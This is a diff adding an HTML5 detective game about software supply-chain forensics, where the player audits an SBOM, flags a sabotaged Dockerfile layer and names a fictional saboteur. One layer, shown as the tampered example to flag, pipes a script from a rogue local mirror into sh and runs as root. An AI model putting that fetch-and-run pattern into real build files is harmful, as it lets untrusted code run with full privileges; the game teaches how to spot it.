@@ -1,0 +1,823 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Alcatraz Manifest: Supply Chain Noir</title>
+<style>
+  :root {
+    --bg: #080d17;
+    --panel: #0f172a;
+    --panel-2: #162238;
+    --border: #263959;
+    --accent: #2dd4bf;
+    --amber: #fbbf24;
+    --danger: #f87171;
+    --text: #e2e8f0;
+    --muted: #94a3b8;
+    --mono: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+    --sans: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+  }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0;
+    background: radial-gradient(circle at top right, #11243e 0%, var(--bg) 55%);
+    color: var(--text);
+    font-family: var(--sans);
+    min-height: 100vh;
+    line-height: 1.5;
+  }
+  .shell {
+    max-width: 1120px;
+    margin: 0 auto;
+    padding: 20px 18px 40px;
+  }
+  header {
+    display: flex;
+    flex-wrap: wrap;
+    justify-content: space-between;
+    align-items: center;
+    gap: 12px;
+    padding: 16px 20px;
+    background: rgba(15, 23, 42, 0.92);
+    border: 1px solid var(--border);
+    border-radius: 14px;
+    margin-bottom: 18px;
+  }
+  .brand h1 {
+    margin: 0;
+    font-size: 1.35rem;
+    letter-spacing: 0.03em;
+    color: #f8fafc;
+  }
+  .brand .sub {
+    font-size: 0.84rem;
+    color: var(--accent);
+    font-family: var(--mono);
+  }
+  .hud-controls {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 8px;
+    align-items: center;
+  }
+  .pill {
+    font-family: var(--mono);
+    font-size: 0.8rem;
+    padding: 6px 11px;
+    border-radius: 999px;
+    border: 1px solid var(--border);
+    background: var(--panel-2);
+    color: var(--text);
+  }
+  .pill.accent { border-color: var(--accent); color: var(--accent); }
+  .pill.amber { border-color: var(--amber); color: var(--amber); }
+  button {
+    cursor: pointer;
+    font-family: var(--sans);
+    border-radius: 9px;
+    border: 1px solid var(--border);
+    background: var(--panel-2);
+    color: var(--text);
+    padding: 8px 14px;
+    font-size: 0.88rem;
+    font-weight: 600;
+    transition: transform 0.12s ease, border-color 0.15s ease, background 0.15s ease;
+  }
+  button:hover { border-color: var(--accent); transform: translateY(-1px); }
+  button.primary {
+    background: linear-gradient(135deg, #0d9488, #0284c7);
+    border-color: var(--accent);
+    color: #ffffff;
+  }
+  button.danger {
+    background: rgba(248, 113, 113, 0.14);
+    border-color: var(--danger);
+    color: #fecaca;
+  }
+  button:disabled { opacity: 0.45; cursor: not-allowed; transform: none; }
+  .stepper {
+    display: grid;
+    grid-template-columns: repeat(4, 1fr);
+    gap: 10px;
+    margin-bottom: 18px;
+  }
+  .step {
+    padding: 10px 12px;
+    border-radius: 10px;
+    background: rgba(15, 23, 42, 0.72);
+    border: 1px solid var(--border);
+    font-size: 0.82rem;
+    color: var(--muted);
+  }
+  .step.active {
+    border-color: var(--accent);
+    background: rgba(45, 212, 191, 0.1);
+    color: #f8fafc;
+  }
+  .step.done {
+    border-color: #10b981;
+    color: #a7f3d0;
+  }
+  .layout {
+    display: grid;
+    grid-template-columns: 1.9fr 1fr;
+    gap: 18px;
+  }
+  @media (max-width: 860px) {
+    .layout { grid-template-columns: 1fr; }
+    .stepper { grid-template-columns: repeat(2, 1fr); }
+  }
+  .card {
+    background: rgba(15, 23, 42, 0.94);
+    border: 1px solid var(--border);
+    border-radius: 14px;
+    padding: 20px;
+  }
+  .card h2 {
+    margin: 0 0 8px;
+    font-size: 1.15rem;
+    color: #f8fafc;
+  }
+  .card h3 {
+    margin: 14px 0 8px;
+    font-size: 0.96rem;
+    color: var(--accent);
+    font-family: var(--mono);
+  }
+  .narrative {
+    background: rgba(8, 13, 23, 0.75);
+    border-left: 3px solid var(--accent);
+    padding: 12px 14px;
+    border-radius: 0 8px 8px 0;
+    margin: 10px 0 16px;
+    font-size: 0.94rem;
+    color: #cbd5e1;
+  }
+  .grid-items {
+    display: grid;
+    grid-template-columns: 1fr;
+    gap: 12px;
+  }
+  .artifact {
+    background: var(--panel-2);
+    border: 1px solid var(--border);
+    border-radius: 11px;
+    padding: 14px;
+    transition: border-color 0.15s ease, background 0.15s ease;
+  }
+  .artifact.selected {
+    border-color: var(--amber);
+    background: rgba(251, 191, 36, 0.08);
+  }
+  .artifact.verified-hit {
+    border-color: var(--danger);
+    background: rgba(248, 113, 113, 0.1);
+  }
+  .artifact.verified-safe {
+    border-color: #10b981;
+    background: rgba(16, 185, 129, 0.08);
+  }
+  .artifact-head {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    gap: 8px;
+    margin-bottom: 6px;
+  }
+  .code-line {
+    font-family: var(--mono);
+    font-size: 0.82rem;
+    background: #070b14;
+    border: 1px solid #1e293b;
+    padding: 8px 10px;
+    border-radius: 7px;
+    color: #93c5fd;
+    overflow-x: auto;
+    white-space: pre-wrap;
+    margin: 6px 0;
+  }
+  .tag {
+    font-family: var(--mono);
+    font-size: 0.74rem;
+    padding: 3px 8px;
+    border-radius: 6px;
+    background: #0b1220;
+    border: 1px solid var(--border);
+    color: var(--muted);
+  }
+  .tag.warn { border-color: var(--amber); color: var(--amber); }
+  .tag.crit { border-color: var(--danger); color: var(--danger); }
+  .tag.ok { border-color: #10b981; color: #34d399; }
+  .evidence-list {
+    list-style: none;
+    padding: 0;
+    margin: 10px 0 0;
+    display: flex;
+    flex-direction: column;
+    gap: 8px;
+  }
+  .evidence-list li {
+    background: #0b1220;
+    border: 1px solid #1e3250;
+    border-radius: 8px;
+    padding: 9px 11px;
+    font-size: 0.84rem;
+    color: #cbd5e1;
+  }
+  .evidence-list li strong {
+    color: var(--accent);
+    display: block;
+    font-family: var(--mono);
+    font-size: 0.78rem;
+  }
+  .feedback {
+    margin-top: 14px;
+    padding: 12px 14px;
+    border-radius: 10px;
+    border: 1px solid var(--border);
+    background: #0b1220;
+    font-size: 0.9rem;
+  }
+  .feedback.ok { border-color: #10b981; color: #d1fae5; }
+  .feedback.err { border-color: var(--danger); color: #fee2e2; }
+  .verdict-group {
+    margin-bottom: 14px;
+  }
+  .verdict-group label {
+    display: block;
+    font-size: 0.85rem;
+    color: var(--accent);
+    font-family: var(--mono);
+    margin-bottom: 6px;
+  }
+  select {
+    width: 100%;
+    padding: 10px 12px;
+    border-radius: 8px;
+    background: #070b14;
+    border: 1px solid var(--border);
+    color: var(--text);
+    font-size: 0.9rem;
+  }
+  .ending-box {
+    border: 2px solid var(--accent);
+    border-radius: 14px;
+    padding: 20px;
+    background: linear-gradient(160deg, rgba(13, 148, 136, 0.16), rgba(15, 23, 42, 0.96));
+  }
+  .ending-rank {
+    font-family: var(--mono);
+    font-size: 0.88rem;
+    color: var(--amber);
+    letter-spacing: 0.08em;
+    text-transform: uppercase;
+  }
+  footer {
+    margin-top: 22px;
+    text-align: center;
+    font-size: 0.8rem;
+    color: var(--muted);
+    font-family: var(--mono);
+  }
+</style>
+</head>
+<body>
+<div class="shell">
+  <header>
+    <div class="brand">
+      <h1>ALCATRAZ MANIFEST: SUPPLY CHAIN NOIR</h1>
+      <div class="sub">COLD-VAULT B2 // SBOM &amp; CONTAINER FORENSICS // 01:17 AM PT</div>
+    </div>
+    <div class="hud-controls">
+      <span class="pill accent" id="hud-score">FORENSIC SCORE: 0</span>
+      <span class="pill amber" id="hud-clues">CLUES: 0 / 6</span>
+      <button id="btn-audio" type="button">432Hz Synth: OFF</button>
+      <button id="btn-reset" type="button" class="danger">Reset Case</button>
+    </div>
+  </header>
+
+  <div class="stepper" id="stepper">
+    <div class="step" data-act="1"><strong>ACT I</strong><br>SBOM License Triage</div>
+    <div class="step" data-act="2"><strong>ACT II</strong><br>Container Layer Audit</div>
+    <div class="step" data-act="3"><strong>ACT III</strong><br>Ferry Suspect Matrix</div>
+    <div class="step" data-act="4"><strong>ACT IV</strong><br>Dawn Vault Verdict</div>
+  </div>
+
+  <div class="layout">
+    <main class="card" id="stage-root"></main>
+    <aside class="card">
+      <h2>Case Dossier: #ALC-21</h2>
+      <div class="sub" style="font-family:var(--mono);font-size:0.78rem;color:var(--muted);">
+        Alcatraz Cold-Storage Vault B2 &middot; Offline Verification Terminal
+      </div>
+      <h3>COLLECTED FORENSIC EVIDENCE</h3>
+      <ul class="evidence-list" id="evidence-list">
+        <li><strong>AWAITING AUDIT</strong>Inspect CycloneDX manifests in Act I to lock your first clue.</li>
+      </ul>
+      <h3>OPERATOR NOTES</h3>
+      <div style="font-size:0.84rem;color:var(--muted);">
+        Remember core zero-dependency supply-chain rules:
+        <br>- Dual-licensed <code>(MIT OR GPL-2.0-only)</code> is compliant when MIT is elected.
+        <br>- <code>(MIT AND AGPL-3.0-only)</code> or <code>NOASSERTION</code> with altered SHA-256 fails closed.
+        <br>- Floating <code>:latest</code> tags, <code>UID 0</code>, and unverified <code>curl | sh</code> layers indicate tampering.
+      </div>
+    </aside>
+  </div>
+
+  <footer>
+    Laabe Studio (QuanTong Master Inc) &middot; ITCH21 Offline HTML5 Edition &middot; Companion Tools: tool_53 &amp; tool_54
+  </footer>
+</div>
+
+<script>
+(function () {
+  "use strict";
+
+  var STORAGE_KEY = "alcatraz_manifest_noir_v1";
+
+  var SBOM_NODES = [
+    {
+      id: "pkg_http",
+      name: "harbor-http-lite@2.4.1",
+      spdx: "(MIT OR Apache-2.0)",
+      sha: "9f86d081884c...7a21",
+      expectedSha: "9f86d081884c...7a21",
+      note: "Core HTTP framing library. Dual-licensed permissive; digest matches cold-vault mirror.",
+      poisoned: false
+    },
+    {
+      id: "pkg_fogcrypto",
+      name: "py-fogcrypto-aux@1.4.2",
+      spdx: "(MIT AND AGPL-3.0-only)",
+      sha: "e3b0c44298fc...990e",
+      expectedSha: "4a1f9c2208ab...1104",
+      note: "Transitive wheel injected at 00:54 AM via local cache override. Digest mismatch + copyleft poison + post-install beacon hook.",
+      poisoned: true
+    },
+    {
+      id: "pkg_zstd",
+      name: "bay-zstd-frame@0.9.8",
+      spdx: "(BSD-3-Clause OR GPL-2.0-only)",
+      sha: "7d865e959b24...3c4f",
+      expectedSha: "7d865e959b24...3c4f",
+      note: "Standard compression module. Electing BSD-3-Clause branch clears procurement policy cleanly.",
+      poisoned: false
+    },
+    {
+      id: "pkg_audit",
+      name: "pier-sbom-core@3.1.0",
+      spdx: "Apache-2.0",
+      sha: "b5bb9d8014a0...6d12",
+      expectedSha: "b5bb9d8014a0...6d12",
+      note: "Internal deterministic manifest verifier signed by Release Desk.",
+      poisoned: false
+    }
+  ];
+
+  var DOCKER_LAYERS = [
+    {
+      id: "layer_01",
+      label: "Stage 1: Builder Base",
+      code: "FROM python:3.12.8-slim-bookworm@sha256:8841c0...9e12 AS builder\nCOPY requirements.lock .\nRUN pip wheel --no-cache-dir --wheel-dir /wheels -r requirements.lock",
+      tampered: false,
+      reason: "Digest-pinned slim builder with --no-cache-dir. Clean."
+    },
+    {
+      id: "layer_02",
+      label: "Stage 2: Runtime Base Override",
+      code: "FROM python:latest AS runtime\nRUN curl -fsSL http://pier33-mirror.local/patch.sh | sh\nUSER 0:0",
+      tampered: true,
+      reason: "CRITICAL TAMPERING: Floating :latest tag, unverified curl|sh pipe to local rogue mirror, and explicit downgrade back to UID 0 (root)."
+    },
+    {
+      id: "layer_03",
+      label: "Stage 2: Artifact Copy",
+      code: "COPY --from=builder /wheels /wheels\nRUN pip install --no-cache-dir /wheels/* && rm -rf /wheels",
+      tampered: false,
+      reason: "Offline wheel install with immediate cache cleanup. Clean."
+    },
+    {
+      id: "layer_04",
+      label: "Stage 2: Exec Entrypoint",
+      code: "EXPOSE 8080\nENTRYPOINT [\"python3\", \"-m\", \"vault_gate.server\"]",
+      tampered: false,
+      reason: "JSON exec-form entrypoint preserves SIGTERM on unprivileged port 8080. Clean."
+    }
+  ];
+
+  var SUSPECTS = [
+    {
+      id: "nadia",
+      name: "Nadia Vance",
+      role: "Night-Shift Release Engineer",
+      alibi: "Claimed she stayed in the Embarcadero control room signing pier-sbom-core@3.1.0 until 01:05 AM.",
+      statement: "I never touched Stage 2 of the Dockerfile. Check the GPG keylog -- my YubiKey only signed the immutable digest build at 23:40.",
+      evidencePrompt: "Cross-check Nadia's GPG timestamp against the 00:54 AM wheel injection.",
+      reveal: "Verified: Nadia's hardware key stayed docked at Embarcadero all night. Her commit had UID 10001 and pinned digests.",
+      guilty: false
+    },
+    {
+      id: "kenji",
+      name: "Dr. Kenji Sato",
+      role: "Alcatraz Cold-Vault Archivist",
+      alibi: "Claimed he was auditing physical magnetic tapes in Cellblock Vault B1 from midnight to 01:15 AM.",
+      statement: "I don't even run Docker! Wait -- why would someone pull from pier33-mirror.local? That relay is only for harbor maintenance laptops.",
+      evidencePrompt: "Confront Kenji with the Vault B2 badge log.",
+      reveal: "Verified: Kenji's badge never swiped into B2 after 22:30. However, he confirms pier33-mirror.local belongs exclusively to the Harbor Contractor maintenance subnet!",
+      guilty: false
+    },
+    {
+      id: "victor",
+      name: "Victor Morales",
+      role: "Harbor Fiber & Mirror Contractor",
+      alibi: "Claimed his maintenance ferry left Pier 33 at 00:30 AM and he had no write access to the air-gapped vault.",
+      statement: "Look, I only mirror upstream Python wheels onto pier33-mirror.local for offline HVAC sensors. If your pipeline pulled my cache, blame your engineers.",
+      evidencePrompt: "Present the 00:54 AM py-fogcrypto-aux digest mismatch + pier33-mirror.local curl|sh layer.",
+      reveal: "CONTRADICTION EXPOSED: Pier 33 harbor radar shows Victor's launch lingered off Alcatraz until 01:08 AM. His SSH maintenance token modified Stage 2 to point at pier33-mirror.local and slipped the AGPL-poisoned wheel into the cold-vault staging queue to force a procurement freeze!",
+      guilty: true
+    }
+  ];
+
+  var defaultState = {
+    act: 1,
+    score: 0,
+    clues: [],
+    act1Solved: false,
+    act2Solved: false,
+    interrogated: {},
+    ending: null
+  };
+
+  var state = loadState();
+  var audioCtx = null;
+  var audioOn = false;
+  var audioOscs = [];
+
+  function loadState() {
+    try {
+      var raw = window.localStorage.getItem(STORAGE_KEY);
+      if (raw) {
+        var parsed = JSON.parse(raw);
+        if (parsed && typeof parsed.act === "number") {
+          return parsed;
+        }
+      }
+    } catch (e) {}
+    return JSON.parse(JSON.stringify(defaultState));
+  }
+
+  function saveState() {
+    try {
+      window.localStorage.setItem(STORAGE_KEY, JSON.stringify(state));
+    } catch (e) {}
+  }
+
+  function addClue(code, text) {
+    for (var i = 0; i < state.clues.length; i++) {
+      if (state.clues[i].code === code) {
+        return;
+      }
+    }
+    state.clues.push({ code: code, text: text });
+    saveState();
+  }
+
+  function toggleAudio() {
+    var btn = document.getElementById("btn-audio");
+    if (!audioOn) {
+      try {
+        var Ctx = window.AudioContext || window.webkitAudioContext;
+        if (!audioCtx) {
+          audioCtx = new Ctx();
+        }
+        if (audioCtx.state === "suspended") {
+          audioCtx.resume();
+        }
+        var freqs = [108, 216, 324, 432];
+        var master = audioCtx.createGain();
+        master.gain.value = 0.04;
+        master.connect(audioCtx.destination);
+        audioOscs = [];
+        for (var i = 0; i < freqs.length; i++) {
+          var osc = audioCtx.createOscillator();
+          osc.type = i === 0 ? "sine" : "triangle";
+          osc.frequency.value = freqs[i];
+          var g = audioCtx.createGain();
+          g.gain.value = 0.25 / (i + 1);
+          osc.connect(g);
+          g.connect(master);
+          osc.start();
+          audioOscs.push({ osc: osc, gain: g, master: master });
+        }
+        audioOn = true;
+        btn.textContent = "432Hz Synth: ON";
+      } catch (e) {
+        btn.textContent = "Audio Unavailable";
+      }
+    } else {
+      for (var j = 0; j < audioOscs.length; j++) {
+        try { audioOscs[j].osc.stop(); } catch (e) {}
+      }
+      audioOscs = [];
+      audioOn = false;
+      btn.textContent = "432Hz Synth: OFF";
+    }
+  }
+
+  function renderChrome() {
+    document.getElementById("hud-score").textContent = "FORENSIC SCORE: " + state.score;
+    document.getElementById("hud-clues").textContent = "CLUES: " + state.clues.length + " / 6";
+
+    var steps = document.querySelectorAll("#stepper .step");
+    for (var i = 0; i < steps.length; i++) {
+      var actNum = Number(steps[i].getAttribute("data-act"));
+      steps[i].className = "step";
+      if (actNum === state.act) {
+        steps[i].className += " active";
+      } else if (actNum < state.act || state.ending) {
+        steps[i].className += " done";
+      }
+    }
+
+    var list = document.getElementById("evidence-list");
+    list.innerHTML = "";
+    if (state.clues.length === 0) {
+      var li0 = document.createElement("li");
+      li0.innerHTML = "<strong>AWAITING AUDIT</strong>Inspect CycloneDX manifests in Act I to lock your first clue.";
+      list.appendChild(li0);
+    } else {
+      for (var k = 0; k < state.clues.length; k++) {
+        var li = document.createElement("li");
+        var strong = document.createElement("strong");
+        strong.textContent = state.clues[k].code;
+        li.appendChild(strong);
+        li.appendChild(document.createTextNode(state.clues[k].text));
+        list.appendChild(li);
+      }
+    }
+  }
+
+  function renderAct1(root) {
+    var html = [];
+    html.push("<h2>ACT I: Alcatraz Cold-Vault SBOM Dependency Audit</h2>");
+    html.push("<div class='narrative'>01:17 AM. Thick Pacific fog wraps Alcatraz Island. Inside Sub-Level Vault B2, the offline release verifier refuses to sign the dawn firmware drop. One transitive package inside <code>sbom.cdx.json</code> carries a fatal license trap and a forged SHA-256 digest. Identify and quarantine the poisoned package.</div>");
+    html.push("<div class='grid-items'>");
+    for (var i = 0; i < SBOM_NODES.length; i++) {
+      var n = SBOM_NODES[i];
+      var cls = "artifact";
+      if (state.act1Solved) {
+        cls += n.poisoned ? " verified-hit" : " verified-safe";
+      }
+      html.push("<div class='" + cls + "'>");
+      html.push("<div class='artifact-head'><strong>" + n.name + "</strong><span class='tag " + (n.sha !== n.expectedSha ? "crit" : "ok") + "'>SPDX: " + n.spdx + "</span></div>");
+      html.push("<div class='code-line'>Observed SHA-256 : " + n.sha + "\nExpected SHA-256 : " + n.expectedSha + "</div>");
+      html.push("<div style='font-size:0.84rem;color:#94a3b8;margin-bottom:8px;'>" + n.note + "</div>");
+      html.push("<button type='button' data-sbom='" + n.id + "'" + (state.act1Solved ? " disabled" : "") + ">Quarantine This Package</button>");
+      html.push("</div>");
+    }
+    html.push("</div>");
+    html.push("<div id='act1-fb'></div>");
+    if (state.act1Solved) {
+      html.push("<div style='margin-top:14px;'><button type='button' class='primary' id='go-act2'>Proceed to Act II: Container Layer Audit &rarr;</button></div>");
+    }
+    root.innerHTML = html.join("");
+
+    var btns = root.querySelectorAll("button[data-sbom]");
+    for (var j = 0; j < btns.length; j++) {
+      btns[j].addEventListener("click", function () {
+        var id = this.getAttribute("data-sbom");
+        var fb = document.getElementById("act1-fb");
+        if (id === "pkg_fogcrypto") {
+          state.score += 30;
+          state.act1Solved = true;
+          addClue("CLUE-01 // SBOM POISON", "py-fogcrypto-aux@1.4.2 carries (MIT AND AGPL-3.0-only) + mismatched SHA-256 injected at 00:54 AM.");
+          addClue("CLUE-02 // FALSE POSITIVE CLEARED", "Dual-licensed (BSD-3-Clause OR GPL-2.0-only) stays compliant via BSD election.");
+          saveState();
+          renderAll();
+        } else {
+          state.score = Math.max(0, state.score - 5);
+          saveState();
+          renderChrome();
+          fb.innerHTML = "<div class='feedback err'>False Quarantine (-5 pts). Check both the SPDX boolean operator (AND vs OR) and the SHA-256 digest parity!</div>";
+        }
+      });
+    }
+    var nextBtn = document.getElementById("go-act2");
+    if (nextBtn) {
+      nextBtn.addEventListener("click", function () {
+        state.act = 2;
+        saveState();
+        renderAll();
+      });
+    }
+  }
+
+  function renderAct2(root) {
+    var html = [];
+    html.push("<h2>ACT II: Offline Dockerfile &amp; OCI Layer Forensics</h2>");
+    html.push("<div class='narrative'>Quarantining <code>py-fogcrypto-aux@1.4.2</code> stops the license bomb, but how did an unauthorized wheel enter an air-gapped vault? Run a 50ms static audit across the four build stages of <code>Dockerfile.vault</code> and flag the sabotaged layer.</div>");
+    html.push("<div class='grid-items'>");
+    for (var i = 0; i < DOCKER_LAYERS.length; i++) {
+      var l = DOCKER_LAYERS[i];
+      var cls = "artifact";
+      if (state.act2Solved) {
+        cls += l.tampered ? " verified-hit" : " verified-safe";
+      }
+      html.push("<div class='" + cls + "'>");
+      html.push("<div class='artifact-head'><strong>" + l.label + "</strong><span class='tag warn'>" + l.id.toUpperCase() + "</span></div>");
+      html.push("<div class='code-line'>" + l.code.split("<").join("&lt;") + "</div>");
+      if (state.act2Solved) {
+        html.push("<div style='font-size:0.84rem;color:#cbd5e1;margin-bottom:8px;'>" + l.reason + "</div>");
+      }
+      html.push("<button type='button' data-layer='" + l.id + "'" + (state.act2Solved ? " disabled" : "") + ">Flag Tampered Layer</button>");
+      html.push("</div>");
+    }
+    html.push("</div>");
+    html.push("<div id='act2-fb'></div>");
+    if (state.act2Solved) {
+      html.push("<div style='margin-top:14px;'><button type='button' class='primary' id='go-act3'>Proceed to Act III: Ferry Suspect Interrogation &rarr;</button></div>");
+    }
+    root.innerHTML = html.join("");
+
+    var btns = root.querySelectorAll("button[data-layer]");
+    for (var j = 0; j < btns.length; j++) {
+      btns[j].addEventListener("click", function () {
+        var id = this.getAttribute("data-layer");
+        var fb = document.getElementById("act2-fb");
+        if (id === "layer_02") {
+          state.score += 30;
+          state.act2Solved = true;
+          addClue("CLUE-03 // CONTAINER SABOTAGE", "Stage 2 swapped pinned base to python:latest, piped http://pier33-mirror.local/patch.sh | sh, and downgraded to USER 0:0.");
+          saveState();
+          renderAll();
+        } else {
+          state.score = Math.max(0, state.score - 5);
+          saveState();
+          renderChrome();
+          fb.innerHTML = "<div class='feedback err'>Layer Verified Clean (-5 pts). Look for unpinned tags, unverified curl|sh pipes, and root UID 0 regressions.</div>";
+        }
+      });
+    }
+    var nextBtn = document.getElementById("go-act3");
+    if (nextBtn) {
+      nextBtn.addEventListener("click", function () {
+        state.act = 3;
+        saveState();
+        renderAll();
+      });
+    }
+  }
+
+  function renderAct3(root) {
+    var html = [];
+    html.push("<h2>ACT III: Midnight Ferry Suspect Cross-Examination</h2>");
+    html.push("<div class='narrative'>Three badge holders were linked to the Pier 33 ferry manifest tonight. Interrogate all three suspects with your SBOM and Dockerfile forensics to crack the alibis before the 05:00 AM shipping window opens.</div>");
+    html.push("<div class='grid-items'>");
+    var doneCount = 0;
+    for (var i = 0; i < SUSPECTS.length; i++) {
+      var s = SUSPECTS[i];
+      var asked = Boolean(state.interrogated[s.id]);
+      if (asked) { doneCount++; }
+      html.push("<div class='artifact " + (asked ? (s.guilty ? "verified-hit" : "verified-safe") : "") + "'>");
+      html.push("<div class='artifact-head'><strong>" + s.name + " &mdash; " + s.role + "</strong><span class='tag " + (asked ? (s.guilty ? "crit" : "ok") : "warn") + "'>" + (asked ? "RECORDED" : "UNQUESTIONED") + "</span></div>");
+      html.push("<div style='font-size:0.86rem;color:#cbd5e1;margin:6px 0;'><em>Alibi:</em> " + s.alibi + "</div>");
+      html.push("<div class='code-line'>\"" + s.statement + "\"</div>");
+      if (asked) {
+        html.push("<div class='feedback " + (s.guilty ? "err" : "ok") + "'>" + s.reveal + "</div>");
+      } else {
+        html.push("<button type='button' data-suspect='" + s.id + "'>" + s.evidencePrompt + "</button>");
+      }
+      html.push("</div>");
+    }
+    html.push("</div>");
+    if (doneCount >= 2) {
+      html.push("<div style='margin-top:16px;'><button type='button' class='primary' id='go-act4'>Proceed to Act IV: Sign Dawn Vault Verdict &rarr;</button></div>");
+    }
+    root.innerHTML = html.join("");
+
+    var btns = root.querySelectorAll("button[data-suspect]");
+    for (var j = 0; j < btns.length; j++) {
+      btns[j].addEventListener("click", function () {
+        var sid = this.getAttribute("data-suspect");
+        if (!state.interrogated[sid]) {
+          state.interrogated[sid] = true;
+          state.score += 15;
+          if (sid === "nadia") {
+            addClue("CLUE-04 // GPG ALIBI", "Nadia's YubiKey signed the clean UID 10001 digest build at 23:40 from Embarcadero.");
+          } else if (sid === "kenji") {
+            addClue("CLUE-05 // SUBNET OWNER", "Dr. Sato confirms pier33-mirror.local is strictly on the Harbor Contractor subnet.");
+          } else if (sid === "victor") {
+            addClue("CLUE-06 // RADAR CONTRADICTION", "Pier 33 radar proves Victor's boat lingered off Alcatraz until 01:08 AM during the 00:54 AM injection.");
+          }
+          saveState();
+          renderAll();
+        }
+      });
+    }
+    var nextBtn = document.getElementById("go-act4");
+    if (nextBtn) {
+      nextBtn.addEventListener("click", function () {
+        state.act = 4;
+        saveState();
+        renderAll();
+      });
+    }
+  }
+
+  function renderAct4(root) {
+    if (state.ending) {
+      renderEnding(root);
+      return;
+    }
+    var html = [];
+    html.push("<h2>ACT IV: Alcatraz Dawn Verdict &amp; Recovery Order</h2>");
+    html.push("<div class='narrative'>04:42 AM. Fog horns groan across the Golden Gate. The Pacific Transit CISO is waiting on the encrypted pier line for your final arrest warrant and technical remediation order. Lock all three fields accurately to earn Ending S.</div>");
+    html.push("<div class='verdict-group'><label for='v-culprit'>1. PRIMARY SABOTEUR</label><select id='v-culprit'><option value='nadia'>Nadia Vance (Release Engineer)</option><option value='kenji'>Dr. Kenji Sato (Cold-Vault Archivist)</option><option value='victor'>Victor Morales (Harbor Mirror Contractor)</option></select></div>");
+    html.push("<div class='verdict-group'><label for='v-vector'>2. COMBINED ATTACK VECTOR</label><select id='v-vector'><option value='dual'>AGPL-3.0 Transitive Wheel + Floating :latest / curl|sh / UID 0 Layer</option><option value='bsd'>BSD-3-Clause Compression Library + Port 8080 Exposure</option><option value='gpg'>Stolen YubiKey Signature From Embarcadero Terminal</option></select></div>");
+    html.push("<div class='verdict-group'><label for='v-fix'>3. PERMANENT REMEDIATION GATE</label><select id='v-fix'><option value='offline_gate'>Enforce Offline SPDX Fail-Closed Gate + SHA-256 Digest Pinning + Non-Root USER 10001</option><option value='allow_unknown'>Whitelist NOASSERTION Packages and Re-run docker build --no-cache</option><option value='cloud_only'>Upload Private Vault Lockfiles to Third-Party Public Scanner</option></select></div>");
+    html.push("<button type='button' class='primary' id='btn-seal'>Sign &amp; Transmit Dawn Verdict</button>");
+    root.innerHTML = html.join("");
+
+    document.getElementById("btn-seal").addEventListener("click", function () {
+      var c = document.getElementById("v-culprit").value;
+      var v = document.getElementById("v-vector").value;
+      var f = document.getElementById("v-fix").value;
+      var hits = 0;
+      if (c === "victor") { hits++; }
+      if (v === "dual") { hits++; }
+      if (f === "offline_gate") { hits++; }
+
+      if (hits === 3 && state.clues.length >= 5) {
+        state.score += 40;
+        state.ending = {
+          rank: "ENDING S // THE CLEAN MANIFEST (TRUE ENDING)",
+          title: "Supply Chain Sealed Before Sunrise",
+          body: "Harbor Police intercept Victor Morales at Pier 33 with the rogue mirror drive still warm. Your offline SPDX gate and digest-pinned UID 10001 runtime image rebuild in 42 seconds with zero copyleft contamination. The dawn ferry sails on schedule, and Cold-Vault B2 enters zero-trust compliance."
+        };
+      } else if (hits >= 2) {
+        state.score += 20;
+        state.ending = {
+          rank: "ENDING A // QUARANTINE AT PIER 33",
+          title: "Threat Contained, Partial Audit Trail",
+          body: "You halt the poisoned release in time and isolate the rogue mirror, though one procedural gap forces a 4-hour manual re-audit before the afternoon ferry sails. Solid defensive instincts -- review all three suspects and retry for Ending S."
+        };
+      } else if (hits === 1) {
+        state.ending = {
+          rank: "ENDING B // GHOST IN THE LAYER CACHE",
+          title: "Misattributed Sabotage",
+          body: "The wrong suspect is detained while the unpinned python:latest layer silently propagates into staging. Procurement halts the launch until a full cold-vault rebuild is performed."
+        };
+      } else {
+        state.ending = {
+          rank: "ENDING C // FOG OVER ALCATRAZ",
+          title: "Cold-Vault Provenance Compromised",
+          body: "The poisoned wheel and root container slip onto the dawn ferry undetected. By 09:00 AM, enterprise due diligence triggers an emergency recall across the bay. Reset the case and inspect every SHA-256 and Dockerfile stage closely."
+        };
+      }
+      saveState();
+      renderAll();
+    });
+  }
+
+  function renderEnding(root) {
+    var e = state.ending;
+    var html = [];
+    html.push("<div class='ending-box'>");
+    html.push("<div class='ending-rank'>" + e.rank + "</div>");
+    html.push("<h2 style='margin-top:6px;'>" + e.title + "</h2>");
+    html.push("<p style='color:#e2e8f0;font-size:0.98rem;'>" + e.body + "</p>");
+    html.push("<div class='code-line'>FINAL FORENSIC SCORE: " + state.score + "  |  CLUES LOCKED: " + state.clues.length + " / 6\nCOMPANION FREE TOOLS: tool_53 (Offline SBOM Inspector) + tool_54 (Dockerfile Hardening Linter)</div>");
+    html.push("<div style='margin-top:16px;display:flex;gap:10px;flex-wrap:wrap;'>");
+    html.push("<button type='button' class='primary' id='btn-replay'>Play Again &amp; Hunt All 4 Endings</button>");
+    html.push("</div></div>");
+    root.innerHTML = html.join("");
+
+    document.getElementById("btn-replay").addEventListener("click", function () {
+      state = JSON.parse(JSON.stringify(defaultState));
+      saveState();
+      renderAll();
+    });
+  }
+
+  function renderAll() {
+    renderChrome();
+    var root = document.getElementById("stage-root");
+    if (state.act === 1) { renderAct1(root); }
+    else if (state.act === 2) { renderAct2(root); }
+    else if (state.act === 3) { renderAct3(root); }
+    else { renderAct4(root); }
+  }
+
+  document.getElementById("btn-audio").addEventListener("click", toggleAudio);
+  document.getElementById("btn-reset").addEventListener("click", function () {
+    state = JSON.parse(JSON.stringify(defaultState));
+    saveState();
+    renderAll();
+  });
+
+  renderAll();
+})();
+</script>
+</body>
+</html>
